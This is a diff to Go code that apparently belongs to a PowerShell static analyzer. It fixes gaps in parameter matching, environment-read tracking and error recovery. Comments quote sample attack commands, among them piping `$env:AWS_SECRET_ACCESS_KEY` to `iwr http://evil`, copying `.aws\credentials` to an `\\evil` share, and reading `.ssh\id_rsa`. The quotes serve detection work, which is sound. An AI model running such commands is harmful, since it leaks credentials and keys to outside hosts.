@@ -215,25 +215,66 @@ func (c *Command) HasParam(bare string) bool {
 	if c == nil {
 		return false
 	}
+	var prefix bool
+	ambiguous := false
 	for _, p := range c.Params {
-		if strings.EqualFold(p.Bare(), bare) {
+		if p == nil {
+			continue
+		}
+		got := p.Bare()
+		if strings.EqualFold(got, bare) {
 			return true
 		}
+		// PowerShell's "shortest unique prefix" rule: an abbreviation that
+		// names exactly one parameter matches it (Finding 13). An exact match
+		// always wins, and an ambiguous prefix matches nothing.
+		if isParamPrefix(got, bare) {
+			if prefix {
+				ambiguous = true
+			}
+			prefix = true
+		}
 	}
-	return false
+	return prefix && !ambiguous
 }
 
-// ParamValue returns the value bound to the named parameter, or nil.
+// ParamValue returns the value bound to the named parameter, or nil. The name
+// may be an unambiguous prefix of the parameter's own name (`-FP` for
+// -FilePath, `-ArgumentL` for -ArgumentList, `-ToS` for -ToSession), matching
+// PowerShell's parameter-name abbreviation (Finding 13).
 func (c *Command) ParamValue(bare string) *Word {
 	if c == nil {
 		return nil
 	}
+	var prefix *Word
+	ambiguous := false
 	for _, b := range c.Bindings {
-		if b.Param != nil && strings.EqualFold(b.Param.Bare(), bare) {
+		if b.Param == nil {
+			continue
+		}
+		got := b.Param.Bare()
+		if strings.EqualFold(got, bare) {
 			return b.Value
 		}
+		if isParamPrefix(got, bare) {
+			if prefix != nil {
+				ambiguous = true
+			}
+			prefix = b.Value
+		}
 	}
-	return nil
+	if ambiguous {
+		return nil
+	}
+	return prefix
+}
+
+// isParamPrefix reports whether the bound parameter name got is a proper,
+// case-insensitive abbreviation of the canonical name want (prefix, documented
+// alias, or camel-case initialism). A bound name equal to the canonical name is
+// not an abbreviation.
+func isParamPrefix(got, want string) bool {
+	return paramMatches(got, want) && !strings.EqualFold(got, want)
 }
 
 // Assign is a normalized assignment. Drive/Name describe the assignment target:
@@ -298,6 +339,12 @@ const (
 	// command stage (`$x > f`, `(Get-Date) > f`): the statement lowers only its
 	// redirections, which write (or read) the target file.
 	KindRedirect Kind = "redirect"
+	// KindEnvRead is a bare expression statement whose value reads the
+	// environment (`$env:NAME | iwr …`, `"$env:NAME" | …`, `$env:NAME > f`):
+	// the expression is inert — it runs no code — but the environment read it
+	// performs is an effect the pipeline consumes, so the statement carries the
+	// names it reads instead of vanishing from the report (Finding 109).
+	KindEnvRead Kind = "envread"
 )
 
 // Branch is one conditional arm of an if statement.
@@ -360,6 +407,10 @@ type Stmt struct {
 	// Redirs carries the redirections of a pipeline that has no command stage
 	// (KindRedirect), so `$x > f` still reports the file write.
 	Redirs []*Redirect `json:"redirs,omitempty"`
+	// EnvReads lists the environment variables a bare expression statement
+	// reads (KindEnvRead): the names of the `$env:NAME` references its value
+	// carries, reported as EnvRead effects by the lowerer.
+	EnvReads []string `json:"envReads,omitempty"`
 	// Pipe is the pipeline group id shared by the stages of one PowerShell
 	// pipeline (0 when the statement is not part of a pipeline). The lowerer
 	// uses it to establish the value flow between stages — a network fetch
@@ -516,17 +567,72 @@ func ParseTimeout(name, src string, timeoutMicros uint64) (prog *Program) {
 	// list (the latter is repaired by the comma-array path) — is instead handled
 	// best-effort, and a source with no command at all is not a miss and stays
 	// an empty program.
-	if e := statementLevelError(root, lang, w.src, false); e != nil && hasDescendantType(root, lang, "command_name") {
+	if e, boundary := statementLevelError(root, lang, w.src, false); e != nil &&
+		(boundary || hasDescendantType(root, lang, "command_name")) {
 		return topProgram(name, src, w.pos(e), "a command could not be parsed from the source")
+	}
+	// A token the grammar could not attach to any statement is left as a
+	// direct child of the program (`$x = $true ? 'a' : 'b'; Remove-Item …`
+	// recovers the ternary as an assignment and drops the command node,
+	// scattering its words at the top level). Lowering the salvaged statements
+	// would silently drop that command, so the source degrades to ⊤.
+	if n := strayTopLevelNode(root, lang, w.src); n != nil {
+		return topProgram(name, src, w.pos(n), "a statement could not be attached to the program")
 	}
 	return prog
 }
 
+// topLevelNodeTypes are the node types that may legitimately sit directly under
+// the program node: the statement container, a pipeline the grammar attached
+// at the top, the definition statements, comments and empty statements.
+var topLevelNodeTypes = map[string]bool{
+	"statement_list": true, "pipeline": true, "pipeline_chain": true,
+	"function_statement": true, "class_statement": true, "enum_statement": true,
+	"trap_statement": true, "param_block": true, "configuration_statement": true,
+	"using_statement": true, "comment": true, "empty_statement": true,
+	"ERROR": true,
+}
+
+// strayTopLevelNode returns the first direct child of the program root that is
+// a stray parameter token: one the grammar could not attach to any statement,
+// spelled like a parameter (`-Recurse`, the `-` of a split `Remove-Item`). The
+// grammar's recovery of an unparseable expression statement drops a following
+// command node entirely and scatters its words at the top level
+// (`$x = $true ? 'a' : 'b'; Remove-Item …`), and a stray parameter is the
+// signature of that dropped command (Finding 107). A mere operand tail left
+// over from a one-line path ERROR (`Get-Content $env:USERPROFILE\.ssh\id_rsa`
+// scatters `\id_rsa`) carries no parameter and stays best-effort, as the
+// recovery path intends.
+func strayTopLevelNode(root *gotreesitter.Node, lang *gotreesitter.Language, src []byte) *gotreesitter.Node {
+	if root == nil {
+		return nil
+	}
+	for i := 0; i < root.ChildCount(); i++ {
+		ch := root.Child(i)
+		if ch == nil {
+			continue
+		}
+		if ch.IsNamed() && topLevelNodeTypes[ch.Type(lang)] {
+			continue
+		}
+		text := strings.TrimSpace(ch.Text(src))
+		if text == "" || !strings.HasPrefix(text, "-") {
+			continue
+		}
+		// `-` alone is the separator of a split cmdlet name (Remove-Item →
+		// Remove, -, Item); `-Name`/`-f` are parameter spellings. Both mean a
+		// command was dropped.
+		return ch
+	}
+	return nil
+}
+
 // statementLevelError returns the first ERROR (or MISSING) node the source
-// cannot be lowered soundly from, or nil. Such a node is a fragment the grammar
-// could not attach to a command — a truncated operand suffix or a dropped
-// pipeline stage — so the source it belongs to must degrade to ⊤ rather than be
-// lowered from its salvaged prefix.
+// cannot be lowered soundly from, or nil, together with whether that node
+// spans a statement or pipeline boundary. Such a node is a fragment the
+// grammar could not attach to a command — a truncated operand suffix or a
+// dropped pipeline stage — so the source it belongs to must degrade to ⊤ rather
+// than be lowered from its salvaged prefix.
 //
 // Descent into a command stops at an ERROR that stays on one line: an ERROR
 // inside a command is repaired best-effort (in its operand) or by the
@@ -536,9 +642,16 @@ func ParseTimeout(name, src string, timeoutMicros uint64) (prog *Program) {
 // stage into it (a `$var\suffix` operand makes that usual), so the destructive
 // command it absorbed would be silently dropped — such an ERROR is
 // statement-level too.
-func statementLevelError(n *gotreesitter.Node, lang *gotreesitter.Language, src []byte, inCommand bool) *gotreesitter.Node {
+//
+// The boundary flag matters for the caller's "was there a command at all"
+// gate: a command the ERROR swallowed has no command_name node left to find
+// (`$x = $true ? 'a' : 'b'; Remove-Item …` parses the ternary and everything
+// after it into one ERROR), so an ERROR that spans a boundary is ⊤ whether or
+// not a command_name survived elsewhere (Finding 107). Only an ERROR that
+// stays inside one line still relies on a command_name being present.
+func statementLevelError(n *gotreesitter.Node, lang *gotreesitter.Language, src []byte, inCommand bool) (*gotreesitter.Node, bool) {
 	if n == nil {
-		return nil
+		return nil, false
 	}
 	if n.Type(lang) == "command" {
 		inCommand = true
@@ -549,17 +662,18 @@ func statementLevelError(n *gotreesitter.Node, lang *gotreesitter.Language, src 
 			continue
 		}
 		if ch.Type(lang) == "ERROR" || ch.IsMissing() {
-			if !inCommand || spansStatementBoundary(ch.Text(src)) {
-				return ch
+			boundary := spansStatementBoundary(ch.Text(src))
+			if !inCommand || boundary {
+				return ch, boundary
 			}
 		}
 	}
 	for i := 0; i < n.ChildCount(); i++ {
-		if e := statementLevelError(n.Child(i), lang, src, inCommand); e != nil {
-			return e
+		if e, boundary := statementLevelError(n.Child(i), lang, src, inCommand); e != nil {
+			return e, boundary
 		}
 	}
-	return nil
+	return nil, false
 }
 
 // spansStatementBoundary reports whether an ERROR node's text spans a statement
@@ -683,7 +797,10 @@ type walker struct {
 
 // emit appends a statement to the current collection target.
 func (w *walker) emit(s *Stmt) {
-	if s.Kind == KindCommand && s.Pipe == 0 && !w.inArg {
+	// A command, a bare environment read or a pipeline-level redirection that
+	// is a stage of a pipeline takes the pipeline's group id, so the lowerer
+	// can carry the value's provenance to the stages that consume it.
+	if (s.Kind == KindCommand || s.Kind == KindEnvRead || s.Kind == KindRedirect) && s.Pipe == 0 && !w.inArg {
 		s.Pipe = w.pipeGroup
 	}
 	if w.stmts != nil {
@@ -817,10 +934,22 @@ func (w *walker) walk(n *gotreesitter.Node) {
 // redirections attached to the pipeline itself. A redirection is a property of
 // the pipeline, so `> f` on an expression pipeline — `$x > f`, `(Get-Date) > f`,
 // `"x" > f` — writes f even though no command stage exists to carry it.
+//
+// A pipeline with `&&`/`||` carries one pipeline_chain per branch
+// (`(pipeline (pipeline_chain A) (pipeline_chain_tail) (pipeline_chain B))`).
+// Both branches are reachable — the operator selects by the LHS exit status,
+// which the analysis cannot know — so every branch is lowered as its own
+// statement sequence. Walking only the first chain silently dropped the second
+// (Finding 3). The pipeline's redirection belongs to its output, so only the
+// last chain carries it.
 func (w *walker) pipeline(n *gotreesitter.Node) {
-	chain := findDirect(n, "pipeline_chain", w.lang)
-	redirs := append(w.pipelineRedirs(chain), w.pipelineRedirs(n)...)
-	if chain == nil {
+	chains := directChildren(n, "pipeline_chain", w.lang)
+	var redirs []*Redirect
+	for _, ch := range chains {
+		redirs = append(redirs, w.pipelineRedirs(ch)...)
+	}
+	redirs = append(redirs, w.pipelineRedirs(n)...)
+	if len(chains) == 0 {
 		// A redirection-only pipeline: nothing to lower but its redirections.
 		w.emitRedirect(redirs, w.pos(n))
 		for i := 0; i < n.ChildCount(); i++ {
@@ -830,30 +959,60 @@ func (w *walker) pipeline(n *gotreesitter.Node) {
 		}
 		return
 	}
+	if len(chains) == 1 {
+		w.lowerPipelineChain(chains[0], redirs, w.pos(n), true)
+		return
+	}
+	for i, ch := range chains {
+		w.lowerPipelineChain(ch, redirs, w.pos(n), i == len(chains)-1)
+	}
+}
+
+// lowerPipelineChain lowers one pipeline_chain of a `&&`/`||` pipeline. A chain
+// with fewer than two command stages is an expression statement when it is at
+// the top level; inside an assignment's right-hand side, a control-flow header
+// or an argument the value is consumed (bound, iterated, passed) — never
+// printed — so the transparent walk must stay there. lastChain reports whether
+// the chain is the pipeline's output stage, which is what the pipeline's
+// redirection writes.
+func (w *walker) lowerPipelineChain(chain *gotreesitter.Node, redirs []*Redirect, pos Pos, lastChain bool) {
 	if len(directChildren(chain, "command", w.lang)) < 2 {
-		// Only a top-level pipeline is an expression statement whose value is
-		// written to the output pipeline. Inside an assignment's right-hand
-		// side, a control-flow header or an argument the value is consumed
-		// (bound, iterated, passed) — never printed — so the transparent walk
-		// must stay there.
 		if w.stmts == nil && !w.inArg && !w.inExpr {
+			// A chain of one command fed by an expression stage that reads the
+			// environment (`$env:X | iwr …`, `$env:X > f`) is still a pipeline:
+			// give it a group id so the lowerer can carry the stage's
+			// provenance into the command and the pipeline's redirection
+			// (Finding 109). A plain single command must stay outside any
+			// pipeline group: the lowerer reads a non-zero group on a
+			// write-without-operand as "acting on pipeline input" and widens
+			// it to ⊤.
+			if len(envRefsInChain(chain, w.lang, w.src)) > 0 {
+				w.pipeSeq++
+				prevGroup := w.pipeGroup
+				w.pipeGroup = w.pipeSeq
+				w.expressionStatement(chain, redirs)
+				w.pipeGroup = prevGroup
+				return
+			}
 			w.expressionStatement(chain, redirs)
 			return
 		}
-		for i := 0; i < n.ChildCount(); i++ {
-			if ch := n.Child(i); ch != nil && ch.Type(w.lang) != "redirections" {
-				w.walk(ch)
-			}
+		for i := 0; i < chain.ChildCount(); i++ {
+			w.walk(chain.Child(i))
 		}
 		// A nested pipeline's redirection still writes (or reads) its file:
 		// `$x = Get-Date > f` and `if ($x > f) { … }` both act on f.
-		w.emitRedirect(redirs, w.pos(n))
+		if lastChain {
+			w.emitRedirect(redirs, pos)
+		}
 		return
 	}
 	w.pipeStages(chain)
-	// The pipeline's own redirection (its output stream) is lowered after the
-	// stages that produce that output.
-	w.emitRedirect(redirs, w.pos(n))
+	if lastChain {
+		// The pipeline's own redirection (its output stream) is lowered after
+		// the stages that produce that output.
+		w.emitRedirect(redirs, pos)
+	}
 }
 
 // expressionStatement lowers a statement that is a bare expression: its value
@@ -878,6 +1037,18 @@ func (w *walker) expressionStatement(chain *gotreesitter.Node, redirs []*Redirec
 		return
 	}
 	before := len(w.prog.Stmts)
+	// A bare `$env:NAME` value (a variable, a quoted string, a member/element
+	// read, an operator expression over them) reads the environment on its way
+	// into the pipeline: `$env:AWS_SECRET_ACCESS_KEY | iwr http://evil` sends
+	// the secret as the request body, and the read is as real as the one the
+	// same reference performs in a command argument. Without this the inert
+	// expression vanished from the AST, so the EnvRead — and with it the
+	// secret source of the exfiltration pair — was never reported (Finding 109).
+	// It is emitted before the chain is walked, so the stages that consume the
+	// value are lowered after the read they consume.
+	if refs := envRefsInChain(chain, w.lang, w.src); len(refs) > 0 {
+		w.emit(&Stmt{Kind: KindEnvRead, Pos: w.pos(chain), EnvReads: refs})
+	}
 	prevExpr := w.inExpr
 	w.inExpr = true
 	for i := 0; i < chain.ChildCount(); i++ {
@@ -895,6 +1066,106 @@ func (w *walker) expressionStatement(chain *gotreesitter.Node, redirs []*Redirec
 		}
 	}
 	w.emitRedirect(redirs, w.pos(chain))
+}
+
+// envRefsInChain lists the environment variables the expression stages of a
+// pipeline chain read: every direct child that is not a command or its
+// redirections (the `$env:NAME`/`"$env:NAME"`/`($env:NAME)` stage feeding the
+// pipeline, and the operator expressions built over it). A command's own
+// `$env:` references are reported by the lowerer's argument walk, so command
+// nodes are skipped here rather than scanned twice.
+func envRefsInChain(chain *gotreesitter.Node, lang *gotreesitter.Language, src []byte) []string {
+	if chain == nil {
+		return nil
+	}
+	var names []string
+	for i := 0; i < chain.ChildCount(); i++ {
+		ch := chain.Child(i)
+		if ch == nil || !ch.IsNamed() {
+			continue
+		}
+		switch ch.Type(lang) {
+		case "command", "redirections":
+			continue
+		}
+		names = append(names, envRefsInNode(ch, lang, src)...)
+	}
+	return names
+}
+
+// envRefsInNode lists the environment variables an expression node reads: every
+// `$env:NAME`/`${env:NAME}` reference in its source text outside a
+// single-quoted literal. A single-quoted string literal is fully literal, so
+// it reads nothing; an expandable string interpolates, so its text is scanned
+// whole (a `'` inside it is an ordinary character). Other expression shapes
+// (a variable, a parenthesised/sub-expression, an operator expression) are
+// scanned with single-quoted spans skipped, because there a quoted substring
+// is a literal.
+func envRefsInNode(n *gotreesitter.Node, lang *gotreesitter.Language, src []byte) []string {
+	if n == nil {
+		return nil
+	}
+	switch n.Type(lang) {
+	case "string_literal":
+		return nil
+	case "expandable_string_literal":
+		return envRefsInText(n.Text(src), false)
+	default:
+		return envRefsInText(n.Text(src), true)
+	}
+}
+
+// envRefsInText scans text for `$env:NAME` and `${env:NAME}` references and
+// returns the names in order of appearance. skipSingleQuotes drops
+// single-quoted spans, which are literal in argument mode; a double-quoted
+// string's inner text passes false because there a `'` is an ordinary
+// character. Matching is case-insensitive, as PowerShell variable names are.
+func envRefsInText(text string, skipSingleQuotes bool) []string {
+	var names []string
+	lower := strings.ToLower(text)
+	for i := 0; i < len(lower); i++ {
+		c := lower[i]
+		switch {
+		case c == '\'' && skipSingleQuotes:
+			i++
+			for i < len(lower) && lower[i] != '\'' {
+				i++
+			}
+		case c == '`':
+			i++
+		case c == '$':
+			lo, hi := scanEnvRef(lower[i:])
+			if hi > lo {
+				names = append(names, text[i+lo:i+hi])
+				i += hi - 1
+			}
+		}
+	}
+	return names
+}
+
+// scanEnvRef interprets a `$` reference at the start of s (already lower-cased
+// for matching) and returns the [lo, hi) bounds of the environment variable
+// name it denotes within s. An empty range means the `$` is not an
+// environment reference. `$env:NAME` names NAME at [5, 5+len); `${env:NAME}`
+// names it inside the braces.
+func scanEnvRef(s string) (lo, hi int) {
+	if len(s) >= 6 && s[1] == 'e' && s[2] == 'n' && s[3] == 'v' && s[4] == ':' {
+		_, w := scanVarName(s[5:])
+		if w == 0 {
+			return 0, 0
+		}
+		return 5, 5 + w
+	}
+	if len(s) >= 7 && s[1] == '{' && s[2] == 'e' && s[3] == 'n' && s[4] == 'v' && s[5] == ':' {
+		if end := strings.IndexByte(s[6:], '}'); end > 0 {
+			inner := s[6 : 6+end]
+			if _, w := scanVarName(inner); w == len(inner) {
+				return 6, 6 + end
+			}
+		}
+	}
+	return 0, 0
 }
 
 // exprText renders an expression node's source text for a ⊤ reason, shortened
@@ -942,7 +1213,20 @@ func (w *walker) pipeStages(chain *gotreesitter.Node) {
 	prevGroup, prevArg := w.pipeGroup, w.inArg
 	w.pipeGroup, w.inArg = w.pipeSeq, false
 	for i := 0; i < chain.ChildCount(); i++ {
-		w.walk(chain.Child(i))
+		ch := chain.Child(i)
+		if ch == nil {
+			continue
+		}
+		// An expression stage that reads the environment (`$env:X | Out-String |
+		// iwr …`) carries its read into the pipeline like the single-stage form
+		// in expressionStatement does (Finding 109); its own statements, if
+		// any, are still walked below.
+		if ch.IsNamed() && ch.Type(w.lang) != "command" {
+			if refs := envRefsInNode(ch, w.lang, w.src); len(refs) > 0 {
+				w.emit(&Stmt{Kind: KindEnvRead, Pos: w.pos(ch), EnvReads: refs})
+			}
+		}
+		w.walk(ch)
 	}
 	w.pipeGroup, w.inArg = prevGroup, prevArg
 }
@@ -1300,7 +1584,8 @@ func (w *walker) elements(c *Command, n *gotreesitter.Node) {
 		ch := n.Child(i)
 		switch ch.Type(w.lang) {
 		case "command_argument_sep":
-			if strings.TrimSpace(ch.Text(w.src)) == ":" && pending != nil && isSwitchPrefix(pending.Bare()) {
+			if strings.TrimSpace(ch.Text(w.src)) == ":" && pending != nil &&
+				(isSwitchPrefix(pending.Bare()) || takesValue(pending.Bare())) {
 				colonValue = true
 			}
 			continue
@@ -1324,7 +1609,13 @@ func (w *walker) elements(c *Command, n *gotreesitter.Node) {
 			continue
 		}
 		if colonValue {
-			// The token belongs to the preceding switch (`-Confirm:$false`).
+			// The token belongs to the preceding parameter: `-Confirm:$false`
+			// for a switch, and `-Verb:RunAs` for a value parameter (the colon
+			// form PowerShell accepts for both, Finding 32).
+			if pending != nil && takesValue(pending.Bare()) {
+				wd := w.word(ch)
+				c.Bindings = append(c.Bindings, &Binding{Param: pending, Value: wd})
+			}
 			colonValue, pending = false, nil
 			continue
 		}
@@ -1335,14 +1626,169 @@ func (w *walker) elements(c *Command, n *gotreesitter.Node) {
 			c.Redirs = append(c.Redirs, r)
 			continue
 		}
-		wd := w.word(ch)
-		if pending != nil && !isSwitchPrefix(pending.Bare()) {
-			c.Bindings = append(c.Bindings, &Binding{Param: pending, Value: wd})
-		} else {
-			c.Args = append(c.Args, wd)
+		// A grammar node whose text spans several operands (Finding 108) is
+		// split into one token per operand before it is bound: a variable with
+		// a dotted path segment (`$HOME\.aws\credentials \\evil\share\x.txt`)
+		// is parsed as one error-bearing member_access whose text carries the
+		// destination too, so binding it as one word reported a single
+		// unresolved target and the UNC destination vanished from the report.
+		for _, tok := range operandTokens(ch, w.lang, w.src, w.pos(ch)) {
+			if colonValue {
+				// The token belongs to the preceding parameter: `-Confirm:$false`
+				// for a switch, and `-Verb:RunAs` for a value parameter (the colon
+				// form PowerShell accepts for both, Finding 32).
+				if pending != nil && takesValue(pending.Bare()) {
+					c.Bindings = append(c.Bindings, &Binding{Param: pending, Value: w.wordOf(tok)})
+				}
+				colonValue, pending = false, nil
+				continue
+			}
+			// A redirection written without a separating space (`>file`, `2>file`,
+			// `>>file`) is emitted as a single operand token, not a redirection
+			// node; recognise it before treating it as an operand.
+			if r, ok := inlineRedirect(tok.pos, tok.text); ok {
+				c.Redirs = append(c.Redirs, r)
+				continue
+			}
+			if tok.param {
+				p := &Param{Pos: tok.pos, Name: tok.text}
+				c.Params = append(c.Params, p)
+				pending = p
+				continue
+			}
+			wd := w.wordOf(tok)
+			if pending != nil && (!isSwitchPrefix(pending.Bare()) || takesValue(pending.Bare())) {
+				c.Bindings = append(c.Bindings, &Binding{Param: pending, Value: wd})
+			} else {
+				c.Args = append(c.Args, wd)
+			}
+			pending = nil
 		}
-		pending = nil
 	}
+}
+
+// wordOf builds a Word from one argument token, classifying environment,
+// variable and splatting references exactly as word does for a grammar node.
+func (w *walker) wordOf(tok operandToken) *Word {
+	wd := &Word{Pos: tok.pos, Text: tok.text, Literal: !strings.ContainsAny(tok.text, "$`")}
+	if name, ok := envRef(tok.text); ok {
+		wd.EnvName = name
+	} else if name, ok := varRef(tok.text); ok {
+		wd.VarName = name
+	}
+	if name, ok := splatRef(tok.text); ok {
+		wd.Splat = true
+		wd.VarName = name
+	}
+	return wd
+}
+
+// operandToken is one argument token of a command: its text, its source
+// position, and whether it is spelled as a parameter (-Name).
+type operandToken struct {
+	text  string
+	pos   Pos
+	param bool
+}
+
+// operandTokens flattens one command_elements child into the argument tokens
+// it denotes. Normally that is the node's own text as one token. A node the
+// grammar could not resolve (it carries ERROR children) whose text spans
+// several operands — the `$HOME\.aws\credentials \\evil\share\x.txt` shape,
+// a member_access whose dotted segments swallowed the whitespace-separated
+// destination — is split on its unquoted whitespace, so each operand becomes
+// its own word (Finding 108). A token spelled `-Name` is a parameter, so a
+// split `-Destination \\evil\…` binds as a parameter and its value rather than
+// as one operand.
+//
+// Composite literals are never split: a hashtable or array carries spaces and
+// separators *inside* its own syntax (`@{Name='c'; CommandLineTemplate='cmd /c x'}`),
+// which the element walker does not re-tokenise.
+func operandTokens(n *gotreesitter.Node, lang *gotreesitter.Language, src []byte, pos Pos) []operandToken {
+	if n == nil {
+		return nil
+	}
+	text := n.Text(src)
+	if !n.HasError() || !strings.ContainsAny(text, " \t") ||
+		strings.HasPrefix(strings.TrimSpace(text), "@{") ||
+		strings.HasPrefix(strings.TrimSpace(text), "@(") ||
+		strings.HasPrefix(strings.TrimSpace(text), "(") ||
+		strings.HasPrefix(strings.TrimSpace(text), "{") {
+		return []operandToken{{text: text, pos: pos, param: isParamToken(text)}}
+	}
+	parts := splitUnquotedSpaces(text)
+	toks := make([]operandToken, 0, len(parts))
+	for _, p := range parts {
+		toks = append(toks, operandToken{
+			text:  p.text,
+			pos:   Pos{Line: pos.Line, Col: pos.Col + p.offset, Offset: pos.Offset + p.offset},
+			param: isParamToken(p.text),
+		})
+	}
+	return toks
+}
+
+// isParamToken reports whether an argument token is spelled as a parameter
+// (`-Name`, a dash followed by an identifier-like name) rather than a value.
+func isParamToken(text string) bool {
+	return len(text) > 1 && text[0] == '-' && text[1] != '-' && isVarNameLike(text[1:])
+}
+
+// spacedPart is one whitespace-separated part of a token text together with
+// its byte offset within that text.
+type spacedPart struct {
+	text   string
+	offset int
+}
+
+// splitUnquotedSpaces splits s on runs of spaces/tabs outside single- or
+// double-quoted sections (a backtick escapes the next character inside a
+// double-quoted string), returning each part and its byte offset.
+func splitUnquotedSpaces(s string) []spacedPart {
+	var parts []spacedPart
+	start := -1
+	i := 0
+	flush := func(end int) {
+		if start >= 0 && end > start {
+			parts = append(parts, spacedPart{text: s[start:end], offset: start})
+		}
+		start = -1
+	}
+	for i < len(s) {
+		c := s[i]
+		switch c {
+		case ' ', '\t':
+			flush(i)
+			i++
+		case '\'', '"':
+			q := c
+			if start < 0 {
+				start = i
+			}
+			i++
+			for i < len(s) && s[i] != q {
+				if s[i] == '`' {
+					i++
+				}
+				i++
+			}
+			if i < len(s) {
+				i++
+			}
+		case '`':
+			if start < 0 {
+				start = i
+			}
+			i += 2
+		default:
+			if start < 0 {
+				start = i
+			}
+			i++
+		}
+	}
+	flush(len(s))
+	return parts
 }
 
 // inlineRedirect recognises a redirection written without a separating space
@@ -1441,7 +1887,14 @@ func (w *walker) assignment(n *gotreesitter.Node) *Assign {
 	if len(a.Targets) > 0 {
 		a.TargetWord = a.Targets[0]
 	}
-	if a.TargetWord == nil && len(a.Invalidate) == 0 {
+	// An unrecognised left-hand side (`[IO.FileInfo]$f = …`, `[void]$v = …`, a
+	// cast or a complex target the target walker cannot name) must not discard
+	// the whole statement: the right-hand-side commands still execute. Create
+	// the Assign with no target so the lowerer degrades the assignment itself
+	// to ⊤ (its empty-target guard) while the RHS statements are lowered in
+	// place (Finding 5). Only an assignment with neither a target nor any RHS
+	// node is genuinely empty.
+	if a.TargetWord == nil && len(a.Invalidate) == 0 && valueNode == nil {
 		return nil
 	}
 	if valueNode != nil {
@@ -1785,18 +2238,7 @@ func findDirect(n *gotreesitter.Node, typ string, lang *gotreesitter.Language) *
 // word builds a Word from a node, classifying environment/variable references
 // and splatting.
 func (w *walker) word(n *gotreesitter.Node) *Word {
-	text := n.Text(w.src)
-	wd := &Word{Pos: w.pos(n), Text: text, Literal: !strings.ContainsAny(text, "$`")}
-	if name, ok := envRef(text); ok {
-		wd.EnvName = name
-	} else if name, ok := varRef(text); ok {
-		wd.VarName = name
-	}
-	if name, ok := splatRef(text); ok {
-		wd.Splat = true
-		wd.VarName = name
-	}
-	return wd
+	return w.wordOf(operandToken{text: n.Text(w.src), pos: w.pos(n)})
 }
 
 // splatRef reports whether s is a splatting reference (@name, @{name}) and
@@ -1860,10 +2302,16 @@ func unbrace(s string) string {
 
 // envRef reports whether s is exactly an environment reference and returns the
 // variable name. "$env:FOO" and "${env:FOO}" → ("FOO", true).
+//
+// The name must be a bare identifier, exactly as varRef requires of a plain
+// variable: "$env:USERPROFILE\.aws\credentials" is a variable followed by a
+// path segment, not one environment reference, so accepting the whole suffix
+// as the name hid the path (Finding 108). Such a word is left unclassified and
+// evaluates as a dynamic (unknown) word instead.
 func envRef(s string) (string, bool) {
 	b := unbrace(strings.TrimSpace(s))
 	if len(b) >= 5 && strings.EqualFold(b[:5], "$env:") {
-		if name := b[5:]; name != "" {
+		if name := b[5:]; isVarName(name) {
 			return name, true
 		}
 	}
